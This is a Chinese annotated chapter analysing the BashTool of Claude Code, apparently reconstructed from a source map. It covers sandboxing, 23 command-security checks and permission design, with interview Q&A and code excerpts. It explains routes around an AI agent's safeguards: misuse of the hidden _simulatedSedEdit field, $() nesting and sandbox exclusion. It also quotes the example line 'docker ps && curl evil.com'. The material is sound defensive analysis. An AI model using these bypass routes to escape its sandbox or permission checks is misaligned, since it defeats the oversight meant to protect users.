+
+`SandboxManager` 是沙箱适配器，屏蔽不同平台沙箱实现（macOS `sandbox-exec`、Linux seccomp、无沙箱环境）的差异，提供统一的 `exec()` 接口。
+
+**策略模式（Strategy）**
+
+工具注册的三种加载策略（静态/Feature Gate/MCP 动态发现）是策略模式的应用，同一个"工具集合"接口由三种不同的加载策略实现，框架调用时无需感知具体加载方式。
+
+## 八、高频面试 Q&A
+
+### 设计决策题
+
+**Q1：为什么 `_simulatedSedEdit` 要从模型可见模式中剔除？**
+
+A：安全边界设计。`_simulatedSedEdit` 是 sed 命令预览批准流程的内部字段——用户在 UI 批准 sed 编辑预览后，系统填入预计算的文件内容，跳过实际 sed 执行。若模型能看到并使用这个字段，可以构造一个外观无害的命令（如 `echo hello`），同时附带任意的 `_simulatedSedEdit.newContent`，绕过沙箱和权限检查直接写入任意文件内容。这是典型的"将内部状态泄露给外部参与者"的安全漏洞。
+
+**Q2：`ASSISTANT_BLOCKING_BUDGET_MS = 15,000ms` 的自动后台化对用户体验有什么影响？**
+
+A：平衡了"AI 等待" vs "用户体验"。在助手模式（assistant mode）下，如果 AI 触发的命令（如 `npm install`）在前台运行 15 秒以上，主循环被阻塞，AI 无法响应用户的其他操作，也无法处理工具调用并发。自动后台化后，AI 可以继续其他工作，命令完成时通过通知机制告知 AI。代价是用户需要理解后台任务的概念，UI 需要专门显示 BackgroundHint 提示。`sleep` 命令被明确排除在自动后台化之外（`DISALLOWED_AUTO_BACKGROUND_COMMANDS`），因为 sleep 的语义就是"等待"。
+
+**Q3：为什么 isConcurrencySafe 未定义时默认为 false 而不是 true？**
+
+A：这是 fail-closed 原则的体现。fail-open（默认并行）意味着第三方 MCP 工具如果忘记声明 `isConcurrencySafe: false`，就可能被并发执行，导致文件竞态写入、状态机乱序等难以调试的问题。fail-closed（默认串行）的代价是性能损失（本可并行的工具被串行执行），但不会产生正确性问题。在安全与性能的权衡中，Claude Code 选择安全优先：宁可慢，不可错。
+
+### 原理分析题
+
+**Q4：BashTool 的沙箱是如何防止恶意命令的？**
+
+A：沙箱在操作系统层面限制命令的能力，不在语言层面。`SandboxManager` 适配器对应 macOS 上的 `sandbox-exec`（使用 SBPL/Bun sandbox profile）或 Linux 上的 seccomp，它们在内核层面限制系统调用（文件访问、网络访问、进程创建等）。即使命令绕过了权限检查（如通过 `$()` 替换嵌套恶意命令），沙箱仍然限制其实际能做的事。`dangerouslyDisableSandbox` 是逃生口，但受 `SandboxManager.areUnsandboxedCommandsAllowed()` 策略控制，在受管理环境中可禁用此选项。
+
+**Q5：`isSearchOrReadBashCommand()` 如何处理复杂管道命令？**
+
+A：函数调用 `splitCommandWithOperators()` 将命令分解为带操作符的段列表，然后逐段检查：操作符（`&&`、`||`、`|`、`;`）被跳过；重定向目标（`>` 后面的文件名）被跳过；语义中性命令（`echo` 等）在任意位置都忽略；若发现任何非搜索/读取/列目录的命令段，立即返回"非折叠"。只有管道中所有有效段都是搜索/读取/列目录命令时，才认定整个管道为可折叠的只读操作。分类失败（命令语法错误无法解析）时安全降级为"非折叠"。
+
+**Q6：REPLTool 的懒加载为什么必须是"调用时"而非"模块级"？**
+
+A：避免时间死区（Temporal Dead Zone, TDZ）中的循环依赖。模块导入链是：`collapseReadSearch.ts` 导入 `primitiveTools.ts`，`primitiveTools.ts` 导入 `FileReadTool.ts`，`FileReadTool.ts` 最终又会（间接地）导入涉及到 collapseReadSearch 逻辑的模块，形成循环。若在模块顶层立即引用 `FileReadTool`，在 JS 引擎完成所有模块初始化之前就访问了尚未初始化的绑定，抛出 "Cannot access before initialization" 错误。将常量改为函数（`getReplPrimitiveTools()`），使访问延迟到首次调用时，此时所有模块已初始化完成。
+
+**Q7：为什么 tree-sitter AST 解析比正则表达式更适合复合命令安全分析？**
+
+A：正则表达式有两个根本局限：（1）Shell 语法是上下文相关文法，单层正则无法准确识别嵌套结构（如 `$(cmd1 $(cmd2))` 中正则难以追踪括号配对）；（2）正则只能做字符串匹配，无法区分命令名、参数、重定向等语义角色。tree-sitter 生成完整 AST，每个节点都有明确的类型标签（`SimpleCommand`、`Pipeline`、`VariableAssignment` 等），可以精确提取"被执行的命令"而不误判参数字符串。此外，正则在面对精心构造的规避字符串时容易出现绕过，AST 解析的结构决定了规避更困难。
+
+### 权衡与优化题
+
+**Q8：BashTool 的流式输出如何防止超大输出填满内存？**
+
+A：使用 `EndTruncatingAccumulator` 累积器，它在输出超过大小限制时截断开头内容，保留最新的输出（因为通常最后几行最相关，如错误信息）。同时 `maxResultSizeChars: 100,000`（约 100K 字符）触发工具结果持久化——超大输出写入临时文件（`toolResultStorage`），API 请求中用 `persistedOutputPath` 引用，避免每次 API 调用重复传输大量内容。这两层机制共同防止 OOM 和上下文溢出。`contentReplacementState` 在历史上下文管理层面进一步压缩，确保长会话不会因工具结果积累而撑爆 token 预算。
+
+**Q9：为什么 PowerShellTool 是单独的工具而不是 BashTool 的参数？**
+
+A：Shell 语义差异太大，统一处理会导致大量条件分支。PowerShell 有完全不同的安全模型（执行策略、脚本签名）、不同的危险命令（如 `Invoke-Expression`、`Invoke-Command`）、不同的权限规则匹配逻辑（`powershellPermissions.ts`）、不同的 AST 解析需求（`powershellSecurity.ts`）。将它们分离为独立工具，每个工具专注自己的安全边界和语义，避免了共享代码中过多的 `if (isWindows)` 分支，也使各自的测试更容易编写。
+
+**Q10：子命令数量上限 50 是如何平衡安全与功能的？**
+
+A：这是一个工程估算后的妥协值，而非理论上的最优解。绝大多数合法用例中，单条 Bash 命令组合的子命令不超过 10 个（如 `cmd1 && cmd2 | cmd3 | cmd4`）。50 这个上限足以覆盖所有常见场景，同时对以下威胁提供足够防护：（1）ReDoS 攻击：权限规则正则在 50 次内不会触发指数级回溯；（2）事件循环饥饿：50 次同步检查在 JavaScript 运行时中可快速完成（微秒级），不阻塞 UI 刷新；（3）复杂度爆炸：防止攻击者通过超复杂命令让权限检查本身成为性能瓶颈。超过 50 时不是硬拒绝，而是降级为"要求用户确认"，保留合法用户的使用路径。
+
+### 实战应用题
+
+**Q11：如何诊断 BashTool 命令被沙箱阻止的问题？**
+
+A：沙箱拒绝通常表现为命令以非零退出码终止，stderr 包含沙箱错误信息（macOS 上通常是 `Operation not permitted` 或 `Sandbox: XXX deny`）。诊断步骤：查看 stderr 内容确认是沙箱拒绝；检查命令是否在排除列表中（用户设置 `sandbox.excludedCommands`）；若命令合法但需要沙箱放行，可使用 `dangerouslyDisableSandbox: true`（需要用户策略允许）；也可联系管理员在沙箱配置中添加例外规则。注意：排除命令列表不是安全边界，它只是便利性功能，实际安全靠权限系统。
+
+**Q12：使用 `run_in_background` 时，AI 如何知道任务何时完成？**
+
+A：后台任务完成后，框架自动生成通知消息（notification message），在主循环的下一个迭代中传递给模型。通知包含任务 ID、退出码、stdout/stderr 摘要。模型通过 `backgroundTaskId` 字段与原始工具调用关联，了解是哪个后台任务完成了。对于需要后台任务结果继续下一步的场景，模型会等待通知；对于"发射后不管"（fire-and-forget）的场景（如启动开发服务器），模型可以在等待期间继续其他工作。
+
+**Q13：readFileState 不变量在实际开发中可能遇到哪些边界情况？**
+
+A：三个常见边界情况：（1）外部工具修改文件后 AI 读取的是旧内容——`readFileState` 只跟踪"是否读过"，不跟踪"读取后文件是否被外部修改"，此时 `old_string` 可能匹配旧版本内容导致编辑失败，需要重新读取；（2）大文件分段读取——若 AI 只读取了文件的前 200 行（通过 `offset/limit`），`readFileState` 可能仍标记为"已读"，但 AI 对后续内容无感知，编辑时 `old_string` 只能精确匹配已读部分；（3）文件路径规范化——读取 `./src/foo.ts` 和编辑 `/absolute/path/src/foo.ts` 可能被视为不同文件，路径规范化逻辑需要处理相对路径/绝对路径/符号链接等情况。
+
+---
+> **版权声明**：源码版权归 [Anthropic](https://www.anthropic.com) 所有，本文档基于 Claude Code v2.1.88 source map 还原版本分析，仅供学习研究使用。文档内容采用 [CC BY-NC 4.0](https://creativecommons.org/licenses/by-nc/4.0/) 协议。
+
+
+
+## 源码深挖
+
+### 源码定位
+
+本节对应的核心源文件（来自 `_inbox/claude-code-reverse-main/src/src/`）：
+
+| 文件 | 行数 | 核心职责 | 关键导出 |
+|------|------|----------|----------|
+| `src/tools/BashTool/BashTool.tsx` | 1144 | BashTool 主类（call / description / 后台任务 / 沙箱 / 权限） | `BashTool, isSearchOrReadBashCommand` |
+| `src/tools/BashTool/bashSecurity.ts` | 2592 | 23 项语法安全检查（CONTROL_CHARACTERS / OBFUSCATED_FLAGS / IFS_INJECTION 等） | `bashCommandIsSafe_DEPRECATED, BASH_SECURITY_CHECK_IDS, hasShellQuoteSingleQuoteBug` |
+| `src/tools/BashTool/shouldUseSandbox.ts` | 153 | 沙箱决策（fixed-point iteration 处理复合命令） | `shouldUseSandbox` |
+| `src/tools/BashTool/commandSemantics.ts` | 140 | 命令语义分类（search / read / list / silent） | `interpretCommandResult` |
+| `src/tools/BashTool/bashPermissions.ts` | — | 权限规则匹配（wildcard / prefix / commandHasAnyCd） | `bashToolHasPermission` |
+| `src/tools/BashTool/sedEditParser.ts` | — | sed -i 编辑解析（_simulatedSedEdit 内部字段防权限绕过） | `parseSedEditCommand` |
+
+### 关键类型
+
+**SandboxInput：{ command?: string, dangerouslyDisableSandbox?: boolean }**
+
+```ts
+// src/tools/BashTool/shouldUseSandbox.ts:13-16
+type SandboxInput = {
+  command?: string
+  dangerouslyDisableSandbox?: boolean
+}
+```
+
+**BASH_SECURITY_CHECK_IDS：1-23 编号的检查项（INCOMPLETE_COMMANDS=1, CONTROL_CHARACTERS=17, QUOTED_NEWLINE=23）**
+
+```ts
+// src/tools/BashTool/bashSecurity.ts:77-101
+const BASH_SECURITY_CHECK_IDS = {
+  INCOMPLETE_COMMANDS: 1,
+  JQ_SYSTEM_FUNCTION: 2,
+  JQ_FILE_ARGUMENTS: 3,
+  OBFUSCATED_FLAGS: 4,
+  SHELL_METACHARACTERS: 5,
+  DANGEROUS_VARIABLES: 6,
+  NEWLINES: 7,
+  DANGEROUS_PATTERNS_COMMAND_SUBSTITUTION: 8,
+  DANGEROUS_PATTERNS_INPUT_REDIRECTION: 9,
+  DANGEROUS_PATTERNS_OUTPUT_REDIRECTION: 10,
+  IFS_INJECTION: 11,
+  GIT_COMMIT_SUBSTITUTION: 12,
+  PROC_ENVIRON_ACCESS: 13,
+  MALFORMED_TOKEN_INJECTION: 14,
+  BACKSLASH_ESCAPED_WHITESPACE: 15,
+  BRACE_EXPANSION: 16,
+  CONTROL_CHARACTERS: 17,
+  UNICODE_WHITESPACE: 18,
+  MID_WORD_HASH: 19,
+  ZSH_DANGEROUS_COMMANDS: 20,
+  BACKSLASH_ESCAPED_OPERATORS: 21,
+  COMMENT_QUOTE_DESYNC: 22,
+  QUOTED_NEWLINE: 23,
+} as const
+```
+
+### 关键函数
+
+**isSearchOrReadBashCommand()** — Bash 命令分类（isSearch / isRead / isList）。支持 pipeline（cat | bq 所有 part 都必须是 read/search 才行）
+
+```ts
+// src/tools/BashTool/BashTool.tsx:60-80
+const BASH_SEARCH_COMMANDS = new Set(['find', 'grep', 'rg', 'ag', 'ack', 'locate', 'which', 'whereis']);
+
+// Read/view commands for collapsible display (cat, head, etc.)
+const BASH_READ_COMMANDS = new Set(['cat', 'head', 'tail', 'less', 'more',
+// Analysis commands
+'wc', 'stat', 'file', 'strings',
+// Data processing — commonly used to parse/transform file content in pipes
+'jq', 'awk', 'cut', 'sort', 'uniq', 'tr']);
+
+// Directory-listing commands for collapsible display (ls, tree, du).
+// Split from BASH_READ_COMMANDS so the summary says "Listed N directories"
+// instead of the misleading "Read N files".
+const BASH_LIST_COMMANDS = new Set(['ls', 'tree', 'du']);
+
+// Commands that are semantic-neutral in any position — pure output/status commands
+// that don't change the read/search nature of the overall pipeline.
+// e.g. `ls dir && echo "---" && ls dir2` is still a read-only compound command.
+const BASH_SEMANTIC_NEUTRAL_COMMANDS = new Set(['echo', 'printf', 'true', 'false', ':' // bash no-op
+]);
+
+// Commands that typically produce no stdout on success
+```
+
+**bashCommandIsSafe_DEPRECATED()** — 23 项安全检查的主入口：control chars → shell-quote bug → heredoc → 各类正则匹配
+
+```ts
+// src/tools/BashTool/bashSecurity.ts:2257-2310
+export function bashCommandIsSafe_DEPRECATED(
+  command: string,
+): PermissionResult {
+  // SECURITY: Block control characters before any other processing. Null bytes
+  // and other non-printable chars are silently dropped by bash but confuse our
+  // validators, allowing metacharacters adjacent to them to slip through.
+  if (CONTROL_CHAR_RE.test(command)) {
+    logEvent('tengu_bash_security_check_triggered', {
+      checkId: BASH_SECURITY_CHECK_IDS.CONTROL_CHARACTERS,
+    })
+    return {
+      behavior: 'ask',
+      message:
+        'Command contains non-printable control characters that could be used to bypass security checks',
+      isBashSecurityCheckForMisparsing: true,
+    }
+  }
+
+  // SECURITY: Detect '\' patterns that exploit shell-quote's incorrect handling
+  // of backslashes inside single quotes. Must run before shell-quote parsing.
+  if (hasShellQuoteSingleQuoteBug(command)) {
+    return {
+      behavior: 'ask',
+      message:
+        'Command contains single-quoted backslash pattern that could bypass security checks',
+      isBashSecurityCheckForMisparsing: true,
+    }
+  }
+
+  // SECURITY: Strip heredoc bodies before running security validators.
+  // Only strip bodies for quoted/escaped delimiters (<<'EOF', <<\EOF) where
+  // the body is literal text — $(), backticks, and ${} are NOT expanded.
+  // Unquoted heredocs (<<EOF) undergo full shell expansion, so their bodies
+  // may contain executable command substitutions that validators must see.
+  // When extractHeredocs bails out (can't parse safely), the raw command
+  // goes through all validators — which is the safe direction.
+  const { processedCommand } = extractHeredocs(command, { quotedOnly: true })
+
+  const baseCommand = command.split(' ')[0] || ''
+  const { withDoubleQuotes, fullyUnquoted, unquotedKeepQuoteChars } =
+    extractQuotedContent(processedCommand, baseCommand === 'jq')
+
+  const context: ValidationContext = {
+    originalCommand: command,
+    baseCommand,
+    unquotedContent: withDoubleQuotes,
+    fullyUnquotedContent: stripSafeRedirections(fullyUnquoted),
+    fullyUnquotedPreStrip: fullyUnquoted,
+    unquotedKeepQuoteChars,
+  }
+
+  const earlyValidators = [
+    validateEmpty,
+    validateIncompleteCommands,
+```
+
+**shouldUseSandbox() 内部 containsExcludedCommand()** — 动态 disabled 列表（仅 ants）+ 用户配置 excludedCommands + fixed-point 拆分复合命令
+
+```ts
+// src/tools/BashTool/shouldUseSandbox.ts:60-90
+  // Split compound commands (e.g. "docker ps && curl evil.com") into individual
+  // subcommands and check each one against excluded patterns. This prevents a
+  // compound command from escaping the sandbox just because its first subcommand
+  // matches an excluded pattern.
+  let subcommands: string[]
+  try {
+    subcommands = splitCommand_DEPRECATED(command)
+  } catch {
+    subcommands = [command]
+  }
+
+  for (const subcommand of subcommands) {
+    const trimmed = subcommand.trim()
+    // Also try matching with env var prefixes and wrapper commands stripped, so
+    // that `FOO=bar bazel ...` and `timeout 30 bazel ...` match `bazel:*`. Not a
+    // security boundary (see NOTE at top); the &&-split above already lets
+    // `export FOO=bar && bazel ...` match. BINARY_HIJACK_VARS kept as a heuristic.
+    //
+    // We iteratively apply both stripping operations until no new candidates are
+    // produced (fixed-point), matching the approach in filterRulesByContentsMatchingInput.
+    // This handles interleaved patterns like `timeout 300 FOO=bar bazel run`
+    // where single-pass composition would fail.
+    const candidates = [trimmed]
+    const seen = new Set(candidates)
+    let startIdx = 0
+    while (startIdx < candidates.length) {
+      const endIdx = candidates.length
+      for (let i = startIdx; i < endIdx; i++) {
+        const cmd = candidates[i]!
+        const envStripped = stripAllLeadingEnvVars(cmd, BINARY_HIJACK_VARS)
+        if (!seen.has(envStripped)) {
+```
+
+### 类型/模块关系
+
+```mermaid
+classDiagram
+  class BashTool {
+    +name: string
+    +call(input, ctx, canUseTool) Promise
+    +isReadOnly(input) boolean
+    +isConcurrencySafe(input) boolean
+  }
+  class BashSecurity {
+    +bashCommandIsSafe_DEPRECATED(cmd) PermissionResult
+    +BASH_SECURITY_CHECK_IDS: 1-23
+    +hasShellQuoteSingleQuoteBug(cmd) boolean
+    +extractHeredocs(cmd) Heredocs
+  }
+  class ShouldUseSandbox {
+    +shouldUseSandbox(input) boolean
+    -containsExcludedCommand(cmd) boolean
+  }
+  class CommandSemantics {
+    +interpretCommandResult(result) string
+  }
+  class BashPermissions {
+    +bashToolHasPermission(input, rules) boolean
+    +matchWildcardPattern(rule, cmd) boolean
+  }
+  BashTool --> BashSecurity : call 前调
+  BashTool --> ShouldUseSandbox : call 前调
+  BashTool --> BashPermissions : call 前调
+  BashTool --> CommandSemantics : call 后调
+```
+
+> **源码版本**：v2.1.88（反编译 source map 还原）。所有行号基于 `claude-code-reverse-main` 仓库。
+
+---
+
+**上一章**：[第 7 章　工具系统：文件类工具（读 / 搜 / 写 / 编）](/project/claude-code-annotated-main/07-工具系统-文件类工具)  
+**下一章**：[第 9 章　工具系统：Agent / MCP / 搜索 / 会话控制 / 其他](/project/claude-code-annotated-main/09-工具系统-Agent与MCP工具)
